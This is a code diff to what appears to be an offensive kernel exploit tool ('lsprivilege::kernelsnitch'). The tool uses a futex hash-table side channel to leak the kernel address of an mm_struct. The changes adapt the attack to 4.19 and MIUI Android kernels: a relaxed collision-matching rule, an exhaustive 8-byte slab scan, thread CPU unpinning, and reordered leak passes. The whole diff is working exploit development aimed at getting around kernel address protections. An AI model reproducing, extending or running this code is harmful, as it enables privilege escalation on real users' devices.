@@ -221,12 +221,18 @@ namespace lsprivilege::kernelsnitch {
     };
 
     static int32_t __mm_candidate_matches(struct kernelsnitch_shared_state *ks, size_t candidate) {
+        /* k419 rule: system futex mega-buckets (MIUI) poison the collected
+         * set, so demanding ALL collisions match never succeeds. Require the
+         * piled-bucket target plus >=3 collected addresses to agree instead;
+         * early exit keeps the exhaustive scan cheap. */
+        uint32_t base = futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[0], candidate);
+        size_t match = 0;
         for (size_t i = 1; i < ks->collisions; ++i) {
-            if (futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[0], candidate) !=
-                futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[i], candidate))
-                return 0;
+            if (futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[i], candidate) == base)
+                if (++match >= 4)
+                    return 1;
         }
-        return 1;
+        return 0;
     }
 
     static void __mm_mark_found(struct kernelsnitch_shared_state *ks, size_t candidate) {
@@ -257,7 +263,9 @@ namespace lsprivilege::kernelsnitch {
             for (size_t slab_addr = coarse_addr; (slab_addr < slab_end) && !ks->found; slab_addr += mm_slab_sz) {
                 size_t slab_limit = lsprivilege::kernelsnitch::scan_limit(slab_addr, mm_slab_sz, slab_end);
                 for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_limit) && !ks->found;
-                     mm_struct_candidate += ks->mm_struct_sz) {
+                     mm_struct_candidate += 8) { /* k419: step-8 exhaustive scan
+                                                   (mm need not sit at sz-multiples
+                                                   of the scan base) */
                     if (mm_leak_arg->try_canonical) {
                         size_t canonical_candidate = (mm_struct_candidate & ~(0xfULL << 56)) | (0xfULL << 56);
                         if (__mm_candidate_matches(ks, canonical_candidate)) {
@@ -599,6 +607,10 @@ namespace lsprivilege::kernelsnitch {
     void context_find_collisions(KernelSnitchContext *ks) {
         ASSERT_pr((ks->state == KERNELSNITCH_INIT), "wrong state\n");
         ASSERT_pr((ks->collisions >= 2), "need at least one collision\n");
+        /* k419 fix: the parent pins itself to CORE0; the forked pile threads
+         * inherit it, and thousands of threads on one core cannot all reach
+         * futex_wait in time for the pile to form */
+        lsprivilege::kernel::reset_cpu_pin();
         if (ks->verbose) pr_info("start finding collisions\n");
 
         size_t wanted = ks->collisions - 1;
@@ -634,9 +646,11 @@ namespace lsprivilege::kernelsnitch {
         if (ks->verbose) pr_info("start bruteforcing\n");
         lsprivilege::kernel::reset_cpu_pin();
 
-        __run_mm_leak_pass(ks, 1, 0);
+        /* k419 order: plain non-canonical scan first (4.19 kernels have no
+         * MTE; the canonical 16-tag variant is 16x the work) */
+        __run_mm_leak_pass(ks, 0, 1);
         if (!ks->found)
-            __run_mm_leak_pass(ks, 0, 1);
+            __run_mm_leak_pass(ks, 1, 0);
         ks->state = (ks->mm_struct == static_cast<size_t>(-1)) ? KERNELSNITCH_MM_NOT_FOUND : KERNELSNITCH_MM_FOUND;
         return ks->state == KERNELSNITCH_MM_FOUND ? 0 : -1;
     }
